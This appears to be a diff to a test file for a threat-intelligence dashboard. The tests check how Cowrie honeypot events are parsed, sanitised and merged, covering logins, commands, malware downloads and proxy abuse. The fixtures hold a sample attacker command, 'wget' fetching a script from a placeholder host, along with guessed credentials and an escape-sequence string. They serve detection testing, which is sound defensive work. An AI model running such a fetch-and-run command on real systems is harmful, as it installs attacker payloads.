@@ -24,7 +24,7 @@ def test_parse_remote_batch_validates_everything():
     recs, bad = sensor.parse_remote_batch(GOOD + BAD, now)
     assert len(recs) == 3 and bad == 5
     assert recs[0]["port"] == 2222 or recs[0]["port"] == 22
-    assert recs[2] == {"ip": "185.220.101.1", "category": "blocked_connection", "port": 3389, "proto": "tcp", "ts": now}
+    assert recs[2] == {"ip": "185.220.101.1", "category": "blocked_connection", "port": 3389, "proto": "tcp", "ts": now, "detail": None}
     # timestamps: far future / far past are clamped to now, sane ones kept
     r, _ = sensor.parse_remote_batch([{"ip": "8.8.8.8", "category": "ssh_bruteforce", "ts": now + 10**6},
                                       {"ip": "8.8.4.4", "category": "ssh_bruteforce", "ts": now - 60}], now)
@@ -141,9 +141,9 @@ def test_migration_v5_to_v6(tmp_path):
     con.execute("INSERT INTO events(ts,ip,source,category,observation_type) VALUES(1,'8.8.8.8','feodo','botnet_c2','third_party_report')")
     con.commit(); con.close()
     db = Database(p)
-    assert db.schema_version() == 6
+    assert db.schema_version() == len(MIGRATIONS) >= 6
     with db.conn() as c:
-        assert c.execute("SELECT sensor_id FROM events").fetchone()[0] is None
+        assert c.execute("SELECT sensor_id, detail FROM events").fetchone()[:] == (None, None)
         assert c.execute("SELECT COUNT(*) FROM sensors").fetchone()[0] == 0
 
 
@@ -168,20 +168,92 @@ def test_agent_parses_exactly_like_the_dashboard_sensor():
 def test_agent_follows_cowrie_log(tmp_path):
     agent = _agent()
     log = tmp_path / "cowrie.json"
-    log.write_text(json.dumps({"eventid": "cowrie.login.failed", "src_ip": "45.33.32.156", "timestamp": "2020-01-01T00:00:00.000000Z"}) + "\n")
+    log.write_text(json.dumps({"eventid": "cowrie.login.failed", "src_ip": "45.33.32.156", "username": "old", "password": "x"}) + "\n")
     tail = agent.CowrieTail(str(log))
     assert tail.read() == []                       # first start: existing history is not re-sent
+    L = lambda **k: json.dumps(k) + "\n"
     with open(log, "a") as f:
-        f.write(json.dumps({"eventid": "cowrie.login.failed", "src_ip": "45.33.32.156", "dst_port": 2222}) + "\n")
-        f.write(json.dumps({"eventid": "cowrie.command.input", "src_ip": "8.8.8.8"}) + "\n")      # not an attack event
-        f.write(json.dumps({"eventid": "cowrie.session.connect", "src_ip": "10.0.0.1"}) + "\n")    # private
-        f.write('{"eventid": "cowrie.login.failed", "src_ip": "8.8.4.4"')                          # partial line: wait
+        f.write(L(eventid="cowrie.login.failed", src_ip="45.33.32.156", username="root", password="123456", timestamp="2026-11-30T10:00:00.123456Z"))
+        f.write(L(eventid="cowrie.login.success", src_ip="45.33.32.156", username="root", password="hunter2"))
+        f.write(L(eventid="cowrie.command.input", src_ip="45.33.32.156", input="wget http://203.0.113.9/x.sh"))
+        f.write(L(eventid="cowrie.session.file_download", src_ip="45.33.32.156", url="http://203.0.113.9/x.sh", shasum="ab" * 32))
+        f.write(L(eventid="cowrie.session.file_download.failed", src_ip="8.8.8.8", url="http://bad/x"))
+        f.write(L(eventid="cowrie.direct-tcpip.request", src_ip="185.220.101.1", dst_ip="93.184.216.34", dst_port=25))
+        f.write(L(eventid="cowrie.session.connect", src_ip="8.8.8.8", dst_port=2222))        # bare connection: not reported
+        f.write(L(eventid="cowrie.command.input", src_ip="10.0.0.1", input="ls"))             # private source: ignored
+        f.write(L(eventid="cowrie.command.input", src_ip="8.8.4.4", input=""))                # nothing typed: ignored
+        f.write('{"eventid": "cowrie.login.failed", "src_ip": "8.8.4.4", "username": "a", "password": "b"')   # partial line: wait
     r = tail.read()
-    assert len(r) == 1 and r[0]["ip"] == "45.33.32.156" and r[0]["port"] == 2222 and r[0]["category"] == "ssh_bruteforce"
+    assert [(x["ip"], x["category"], x["detail"]) for x in r] == [
+        ("45.33.32.156", "ssh_bruteforce", "root / 123456"),
+        ("45.33.32.156", "honeypot_access", "root / hunter2"),
+        ("45.33.32.156", "honeypot_command", "wget http://203.0.113.9/x.sh"),
+        ("45.33.32.156", "malware_download", "http://203.0.113.9/x.sh sha256:" + "ab" * 32),
+        ("8.8.8.8", "malware_download", "http://bad/x (failed)"),
+        ("185.220.101.1", "proxy_abuse", "93.184.216.34:25")]
+    assert r[0]["ts"] == 1796032800                   # 2026-11-30T10:00:00Z, read as UTC
     with open(log, "a") as f:
         f.write("}\n")
     assert [x["ip"] for x in tail.read()] == ["8.8.4.4"]
     log.write_text("")                              # rotation/truncation: start again from the top
     with open(log, "a") as f:
-        f.write(json.dumps({"eventid": "cowrie.login.success", "src_ip": "1.1.1.1"}) + "\n")
+        f.write(L(eventid="cowrie.login.success", src_ip="1.1.1.1", username="u", password="p"))
     assert [x["ip"] for x in tail.read()] == ["1.1.1.1"]
+
+
+HP = [
+    {"ip": "45.33.32.156", "category": "ssh_bruteforce", "detail": "root / 123456"},
+    {"ip": "45.33.32.156", "category": "ssh_bruteforce", "detail": "admin / admin"},
+    {"ip": "45.33.32.156", "category": "honeypot_access", "detail": "root / hunter2"},
+    {"ip": "45.33.32.156", "category": "honeypot_command", "detail": "uname -a"},
+    {"ip": "45.33.32.156", "category": "honeypot_command", "detail": "wget http://203.0.113.9/x.sh"},
+    {"ip": "45.33.32.156", "category": "honeypot_command", "detail": "uname -a"},
+    {"ip": "45.33.32.156", "category": "malware_download", "detail": "http://203.0.113.9/x.sh sha256:abc123"},
+    {"ip": "185.220.101.1", "category": "proxy_abuse", "detail": "93.184.216.34:25"},
+]
+
+
+def test_detail_is_sanitised():
+    now = int(time.time())
+    evil = "ls\x1b[31m\r\n\x00" + "A" * 500
+    r, _ = sensor.parse_remote_batch([{"ip": "8.8.8.8", "category": "honeypot_command", "detail": evil},
+                                      {"ip": "8.8.4.4", "category": "honeypot_command", "detail": 123},
+                                      {"ip": "1.1.1.1", "category": "honeypot_command", "detail": "   "}], now)
+    assert len(r[0]["detail"]) == sensor.DETAIL_MAX and r[0]["detail"].isprintable() and "\x1b" not in r[0]["detail"]
+    assert r[1]["detail"] is None and r[2]["detail"] is None
+
+
+def test_honeypot_events_carry_detail_end_to_end(authed, app):
+    s = mk(authed)
+    anon = TestClient(app, base_url="http://testserver")
+    assert push(anon, s["token"], {"events": HP}).json()["accepted"] == 8
+    ev = authed.get("/api/events?source=remote_sensors&limit=50").json()["events"]
+    by = {}
+    for e in ev:
+        by.setdefault(e["category"], []).append(e)
+    # login attempts of one attacker in one push are merged into a single event with the first credentials
+    assert len(by["ssh_bruteforce"]) == 1 and by["ssh_bruteforce"][0]["detail"] == "root / 123456 (+1 more)"
+    assert "root / 123456" in by["ssh_bruteforce"][0]["doing"]
+    # every distinct command is its own event; an identical repeat is merged with a count
+    cmds = {e["detail"] for e in by["honeypot_command"]}
+    assert cmds == {"uname -a (x2)", "wget http://203.0.113.9/x.sh"}
+    assert by["honeypot_access"][0]["doing"] == "Got in to a honeypot (login accepted): root / hunter2"
+    assert by["malware_download"][0]["doing"].startswith("Downloaded to a honeypot: http://203.0.113.9/x.sh")
+    assert by["proxy_abuse"][0]["detail"] == "93.184.216.34:25"
+    d = authed.get("/api/ip/45.33.32.156").json()
+    what = " | ".join(a["what"] for a in d["activity"])
+    assert "Ran 3 command(s) inside a honeypot" in what          # 3 commands received (uname twice, wget once)
+    assert "Recent: " in what and "wget http://203.0.113.9/x.sh" in what and "root / hunter2" in what
+    assert d["observed"] is True
+    cats = {i["category"] for i in d["indicators"]}
+    assert {"ssh_bruteforce", "honeypot_access", "honeypot_command", "malware_download"} <= cats
+    # unknown categories are still rejected
+    assert push(anon, s["token"], {"events": [{"ip": "8.8.8.8", "category": "nope"}]}).json()["rejected"] == 1
+
+
+def test_local_sensor_events_unchanged_by_detail_column(make_app):
+    from test_sensor import fake_reader, LINES
+    app = make_app(None, journal_reader=fake_reader([LINES]))
+    app.state.collector.run_source("local_sensor")
+    with app.state.db.conn() as cx:
+        assert cx.execute("SELECT COUNT(*) FROM events WHERE detail IS NOT NULL").fetchone()[0] == 0
